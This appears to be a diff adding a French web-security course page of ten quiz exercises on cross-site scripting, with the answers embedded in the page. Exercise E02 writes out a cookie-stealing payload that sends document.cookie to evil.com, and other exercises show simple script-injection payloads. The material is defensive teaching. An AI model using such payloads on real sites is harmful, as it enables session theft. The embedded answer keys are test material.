@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>Exercices S03 — XSS | Formation Sécurité Web</title>
+  <link rel="stylesheet" href="../shared.css">
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S03 — Exercices XSS</span>
+  <a class="back-link" href="cours.html">← Cours</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">Exercices S03</div>
+    <a href="#ex1" class="nav-link">E01 — Type XSS</a>
+    <a href="#ex2" class="nav-link">E02 — Impact cookies</a>
+    <a href="#ex3" class="nav-link">E03 — Stored vs Reflected</a>
+    <a href="#ex4" class="nav-link">E04 — DOM sink</a>
+    <a href="#ex5" class="nav-link">E05 — Défense principale</a>
+    <a href="#ex6" class="nav-link">E06 — CSP nonce</a>
+    <a href="#ex7" class="nav-link">E07 — Cookie HttpOnly</a>
+    <a href="#ex8" class="nav-link">E08 — Framework XSS</a>
+    <a href="#ex9" class="nav-link">E09 — DOMPurify</a>
+    <a href="#ex10" class="nav-link">E10 — OWASP A03 XSS</a>
+    <a href="cours.html" class="nav-link" style="margin-top:1rem;color:var(--sec)">← Cours S03</a>
+    <a href="mini-projet/index.html" class="nav-link" style="color:var(--yellow)">→ Mini-projet</a>
+  </nav>
+  <main class="content">
+    <div style="font-size:0.72rem;font-weight:700;letter-spacing:2px;text-transform:uppercase;color:var(--sec);margin-bottom:1rem">EXERCICES S03 — XSS</div>
+    <h1 style="margin-bottom:1.5rem">10 exercices sur le Cross-Site Scripting</h1>
+
+    <div class="exo-card" id="ex1">
+      <div class="exo-num">E01</div>
+      <div class="exo-title">Type de XSS</div>
+      <p>Un attaquant poste <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> dans un commentaire. Ce commentaire est sauvegardé en base de données et affiché à tous les visiteurs. Quel type de XSS est-ce ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex1" value="0"> A. Reflected XSS</label>
+        <label class="qcm-opt"><input type="radio" name="ex1" value="1"> B. Stored XSS (Persistent)</label>
+        <label class="qcm-opt"><input type="radio" name="ex1" value="2"> C. DOM-based XSS</label>
+        <label class="qcm-opt"><input type="radio" name="ex1" value="3"> D. Blind XSS</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex1',1,'Stored XSS : le payload est persisté en base de données et servi à tous les visiteurs. C\'est la forme la plus dangereuse car passive — la victime n\'a pas besoin de cliquer sur un lien.')">Valider</button>
+      <div class="feedback" id="ex1-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex2">
+      <div class="exo-num">E02</div>
+      <div class="exo-title">Impact — vol de session</div>
+      <p>Un attaquant injecte <code>new Image().src='https://evil.com/steal?c='+document.cookie</code>. Que se passe-t-il si le cookie de session n'est pas HttpOnly ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex2" value="0"> A. Rien, document.cookie est vide en production</label>
+        <label class="qcm-opt"><input type="radio" name="ex2" value="1"> B. Le cookie de session est envoyé à evil.com → session hijacking</label>
+        <label class="qcm-opt"><input type="radio" name="ex2" value="2"> C. Le navigateur bloque les requêtes vers d'autres domaines</label>
+        <label class="qcm-opt"><input type="radio" name="ex2" value="3"> D. document.cookie nécessite les droits admin pour être lu</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex2',1,'Sans HttpOnly, document.cookie est accessible par tout JavaScript sur la page. Le cookie de session est exfiltré vers evil.com via la requête image, permettant à l\'attaquant de se connecter à la place de la victime.')">Valider</button>
+      <div class="feedback" id="ex2-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex3">
+      <div class="exo-num">E03</div>
+      <div class="exo-title">Stored vs Reflected</div>
+      <p>Quelle est la principale différence entre Stored et Reflected XSS ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex3" value="0"> A. Stored XSS utilise JavaScript, Reflected XSS utilise HTML</label>
+        <label class="qcm-opt"><input type="radio" name="ex3" value="1"> B. Stored XSS est persisté en DB, Reflected XSS est dans la réponse immédiate</label>
+        <label class="qcm-opt"><input type="radio" name="ex3" value="2"> C. Reflected XSS touche plus de victimes que Stored XSS</label>
+        <label class="qcm-opt"><input type="radio" name="ex3" value="3"> D. Stored XSS ne fonctionne que sur les forums</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex3',1,'Stored XSS persiste le payload en base de données — chaque visiteur est automatiquement victime. Reflected XSS nécessite que la victime clique sur un lien malveillant (URL avec payload).')">Valider</button>
+      <div class="feedback" id="ex3-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex4">
+      <div class="exo-num">E04</div>
+      <div class="exo-title">DOM XSS — Sink dangereux</div>
+      <p>Lequel de ces sinks JavaScript peut mener à une DOM XSS si alimenté par <code>location.hash</code> ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex4" value="0"> A. <code>element.textContent = location.hash</code></label>
+        <label class="qcm-opt"><input type="radio" name="ex4" value="1"> B. <code>element.innerHTML = location.hash</code></label>
+        <label class="qcm-opt"><input type="radio" name="ex4" value="2"> C. <code>console.log(location.hash)</code></label>
+        <label class="qcm-opt"><input type="radio" name="ex4" value="3"> D. <code>element.setAttribute('data-val', location.hash)</code></label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex4',1,'innerHTML parse et exécute le HTML, incluant les balises script et event handlers. textContent affiche le texte brut sans interprétation HTML — c\'est le sink sûr. setAttribute sur data-* est aussi sûr.')">Valider</button>
+      <div class="feedback" id="ex4-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex5">
+      <div class="exo-num">E05</div>
+      <div class="exo-title">Défense principale contre XSS</div>
+      <p>Quelle est la défense fondamentale contre XSS côté serveur ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex5" value="0"> A. Bloquer les requêtes contenant le mot "script"</label>
+        <label class="qcm-opt"><input type="radio" name="ex5" value="1"> B. Output encoding — encoder toutes les sorties HTML</label>
+        <label class="qcm-opt"><input type="radio" name="ex5" value="2"> C. Limiter les inputs à 50 caractères</label>
+        <label class="qcm-opt"><input type="radio" name="ex5" value="3"> D. Utiliser HTTPS sur le serveur</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex5',1,'L\'output encoding transforme les caractères spéciaux HTML (&lt; &gt; &amp; etc.) en entités HTML. Même si l\'attaquant injecte &lt;script&gt;, le navigateur l\'affiche comme texte et ne l\'exécute pas.')">Valider</button>
+      <div class="feedback" id="ex5-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex6">
+      <div class="exo-num">E06</div>
+      <div class="exo-title">Content Security Policy — nonce</div>
+      <p>Avec une CSP <code>script-src 'nonce-ABC123'</code>, quel script s'exécutera ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex6" value="0"> A. <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> (inline sans nonce)</label>
+        <label class="qcm-opt"><input type="radio" name="ex6" value="1"> B. <code>&lt;script nonce="ABC123"&gt;...&lt;/script&gt;</code></label>
+        <label class="qcm-opt"><input type="radio" name="ex6" value="2"> C. <code>&lt;script nonce="XYZ999"&gt;...&lt;/script&gt;</code> (nonce différent)</label>
+        <label class="qcm-opt"><input type="radio" name="ex6" value="3"> D. Tous les scripts inline s'exécutent toujours</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex6',1,'Avec un nonce CSP, seuls les scripts portant le nonce correspondant s\'exécutent. Un payload XSS injecté ne connaît pas le nonce (généré aléatoirement par le serveur à chaque requête) et est donc bloqué.')">Valider</button>
+      <div class="feedback" id="ex6-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex7">
+      <div class="exo-num">E07</div>
+      <div class="exo-title">Cookie HttpOnly</div>
+      <p>Un cookie de session a le flag <code>HttpOnly</code>. Qu'est-ce que cela implique ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex7" value="0"> A. Le cookie n'est envoyé qu'en HTTPS</label>
+        <label class="qcm-opt"><input type="radio" name="ex7" value="1"> B. Le cookie est inaccessible via document.cookie en JavaScript</label>
+        <label class="qcm-opt"><input type="radio" name="ex7" value="2"> C. Le cookie est chiffré dans le navigateur</label>
+        <label class="qcm-opt"><input type="radio" name="ex7" value="3"> D. Le cookie expire après 1 heure</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex7',1,'HttpOnly empêche JavaScript d\'accéder au cookie via document.cookie. Même en cas de XSS, le payload ne peut pas voler le cookie de session. Le flag Secure (HTTPS uniquement) est distinct.')">Valider</button>
+      <div class="feedback" id="ex7-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex8">
+      <div class="exo-num">E08</div>
+      <div class="exo-title">XSS dans les frameworks</div>
+      <p>En React, quelle pratique crée une vulnérabilité XSS ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex8" value="0"> A. <code>&lt;p&gt;{userContent}&lt;/p&gt;</code> — interpolation normale</label>
+        <label class="qcm-opt"><input type="radio" name="ex8" value="1"> B. <code>dangerouslySetInnerHTML={{"{{"}}__html: userContent{"}}"}} </code></label>
+        <label class="qcm-opt"><input type="radio" name="ex8" value="2"> C. <code>useState(userContent)</code></label>
+        <label class="qcm-opt"><input type="radio" name="ex8" value="3"> D. <code>useEffect(() => fetch(url), [url])</code></label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex8',1,'dangerouslySetInnerHTML bypasse la protection XSS intégrée de React et injecte du HTML brut dans le DOM. L\'interpolation normale {userContent} est automatiquement échappée par React.')">Valider</button>
+      <div class="feedback" id="ex8-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex9">
+      <div class="exo-num">E09</div>
+      <div class="exo-title">DOMPurify</div>
+      <p>Quand utiliser DOMPurify plutôt que htmlEscape basique ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex9" value="0"> A. Pour toutes les sorties texte dans l'application</label>
+        <label class="qcm-opt"><input type="radio" name="ex9" value="1"> B. Quand on doit afficher du HTML riche fourni par l'utilisateur (éditeurs WYSIWYG)</label>
+        <label class="qcm-opt"><input type="radio" name="ex9" value="2"> C. Pour chiffrer les données utilisateur avant stockage</label>
+        <label class="qcm-opt"><input type="radio" name="ex9" value="3"> D. DOMPurify remplace entièrement le besoin de CSP</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex9',1,'htmlEscape transforme TOUT en texte brut (les balises s\'affichent). DOMPurify garde les balises HTML légitimes (&lt;b&gt;, &lt;em&gt;) en supprimant les balises et attributs dangereux (&lt;script&gt;, onerror=).')">Valider</button>
+      <div class="feedback" id="ex9-fb"></div>
+    </div>
+
+    <div class="exo-card" id="ex10">
+      <div class="exo-num">E10</div>
+      <div class="exo-title">OWASP A03 — classification XSS</div>
+      <p>Dans l'OWASP Top 10 2021, dans quelle catégorie XSS est-il classé ?</p>
+      <div class="qcm-options">
+        <label class="qcm-opt"><input type="radio" name="ex10" value="0"> A. A01 — Broken Access Control</label>
+        <label class="qcm-opt"><input type="radio" name="ex10" value="1"> B. A03 — Injection</label>
+        <label class="qcm-opt"><input type="radio" name="ex10" value="2"> C. A07 — Identification & Authentication Failures</label>
+        <label class="qcm-opt"><input type="radio" name="ex10" value="3"> D. XSS a sa propre catégorie A10</label>
+      </div>
+      <button class="btn btn-sec" onclick="checkQCM('ex10',1,'En 2021, XSS a été fusionné dans A03 Injection car le mécanisme est le même : des données non fiables interprétées comme du code. En 2017, XSS avait sa propre catégorie A07.')">Valider</button>
+      <div class="feedback" id="ex10-fb"></div>
+    </div>
+
+    <div style="display:flex;gap:0.7rem;flex-wrap:wrap;margin-top:2rem">
+      <a href="cours.html" class="btn btn-sec">← Cours S03</a>
+      <a href="mini-projet/index.html" class="btn btn-primary">👾 XSS Playground</a>
+      <a href="../quiz/quiz.html?module=S03" class="btn btn-blue">📝 QCM S03</a>
+    </div>
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · S03 — Exercices XSS</footer>
+<script src="../shared.js" defer></script>
+<script src="exercices.js" defer></script>
+</body>
+</html>
